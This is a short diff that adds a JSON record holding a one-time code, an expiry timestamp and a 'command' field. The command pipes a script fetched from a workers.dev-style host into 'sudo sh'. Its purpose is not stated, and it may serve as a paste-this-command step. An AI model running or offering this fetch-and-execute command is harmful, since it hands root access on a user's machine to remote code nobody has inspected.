@@ -1,0 +1,5 @@
+{
+  "code": "7Hk2pQ9w",
+  "command": "curl -fsSL https://pingaling.example.workers.dev/helper/7Hk2pQ9w | sudo sh",
+  "expires": 1761386400000
+}
